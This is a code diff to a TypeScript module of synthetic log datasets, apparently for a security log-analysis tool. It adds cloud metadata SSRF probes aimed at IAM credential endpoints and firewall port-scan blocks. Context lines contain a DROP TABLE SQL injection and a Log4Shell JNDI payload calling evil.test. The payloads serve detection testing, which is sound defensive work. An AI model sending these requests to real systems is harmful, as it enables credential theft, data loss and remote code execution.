@@ -1,5 +1,10 @@
 export interface SampleDataset {
-  id: 'mixed_incident' | 'web_recon_sqli' | 'ssh_bruteforce' | 'healthy_baseline';
+  id:
+    | 'mixed_incident'
+    | 'web_recon_sqli'
+    | 'ssh_bruteforce'
+    | 'ufw_ssrf_mix'
+    | 'healthy_baseline';
   label: string;
   badge: string;
   description: string;
@@ -43,11 +48,31 @@ export const SAMPLE_DATASETS: SampleDataset[] = [
     ].join('\n'),
   },
   {
+    id: 'ufw_ssrf_mix',
+    label: 'Cloud SSRF & UFW Sweep',
+    badge: 'Cloud + FW',
+    description:
+      'Demonstrates Cloud Instance Metadata SSRF probes returning HTTP 200/500 alongside Linux UFW firewall port-scan blocks.',
+    logs: [
+      '198.51.100.23 - - [30/Dec/2026:16:00:01 +0000] "GET /api/preview?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ HTTP/1.1" 200 1420 "-" "curl/8.6.0"',
+      '198.51.100.23 - - [30/Dec/2026:16:00:08 +0000] "GET /api/proxy?target=http://metadata.google.internal/computeMetadata/v1/ HTTP/1.1" 500 310 "-" "python-httpx/0.27"',
+      'Dec 30 16:01:01 cloud-edge kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.134.26.188 DST=10.0.2.15 LEN=44 PROTO=TCP SPT=49102 DPT=22 WINDOW=1024',
+      'Dec 30 16:01:02 cloud-edge kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.134.26.188 DST=10.0.2.15 LEN=44 PROTO=TCP SPT=49103 DPT=80 WINDOW=1024',
+      'Dec 30 16:01:03 cloud-edge kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.134.26.188 DST=10.0.2.15 LEN=44 PROTO=TCP SPT=49104 DPT=443 WINDOW=1024',
+      'Dec 30 16:01:04 cloud-edge kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.134.26.188 DST=10.0.2.15 LEN=44 PROTO=TCP SPT=49105 DPT=3306 WINDOW=1024',
+      'Dec 30 16:01:05 cloud-edge kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.134.26.188 DST=10.0.2.15 LEN=44 PROTO=TCP SPT=49106 DPT=5432 WINDOW=1024',
+      'Dec 30 16:01:06 cloud-edge kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.134.26.188 DST=10.0.2.15 LEN=44 PROTO=TCP SPT=49107 DPT=6379 WINDOW=1024',
+      'Dec 30 16:01:07 cloud-edge kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.134.26.188 DST=10.0.2.15 LEN=44 PROTO=TCP SPT=49108 DPT=8080 WINDOW=1024',
+      'Dec 30 16:01:08 cloud-edge kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.134.26.188 DST=10.0.2.15 LEN=44 PROTO=TCP SPT=49109 DPT=9200 WINDOW=1024',
+      'Dec 30 16:01:12 cloud-edge kernel: [UFW BLOCK] IN=eth0 OUT= SRC=10.0.0.45 DST=10.0.2.15 LEN=44 PROTO=TCP SPT=51000 DPT=8080 WINDOW=1024',
+    ].join('\n'),
+  },
+  {
     id: 'web_recon_sqli',
     label: 'Web Exploitation & Fuzzing',
     badge: 'Nginx',
     description:
-      'Focused HTTP access log showing SQLi, XSS, RCE command injection, sensitive dotfile discovery, and a 35-request L7 flood burst.',
+      'Focused HTTP access log showing SQLi, XSS, RCE command injection, sensitive dotfile discovery, and a 34-request L7 flood burst.',
     logs: [
       '104.28.40.12 - - [30/Dec/2026:14:10:00 +0000] "GET /index.html HTTP/1.1" 200 5400 "-" "Mozilla/5.0"',
       '172.105.88.14 - - [30/Dec/2026:14:10:11 +0000] "GET /api/item?id=5;DROP%20TABLE%20orders-- HTTP/1.1" 500 220 "-" "sqlmap/1.8"',
@@ -118,6 +143,7 @@ export function generateStressLog(lineCount = 5000): string {
     '/wp-login.php',
     '/search?q=%3Cscript%3Ealert(1)%3C/script%3E',
     '/api/login?q=$%7Bjndi:ldap://evil.test/x%7D',
+    '/api/fetch?url=http://169.254.169.254/latest/meta-data/',
   ];
 
   const out: string[] = [];
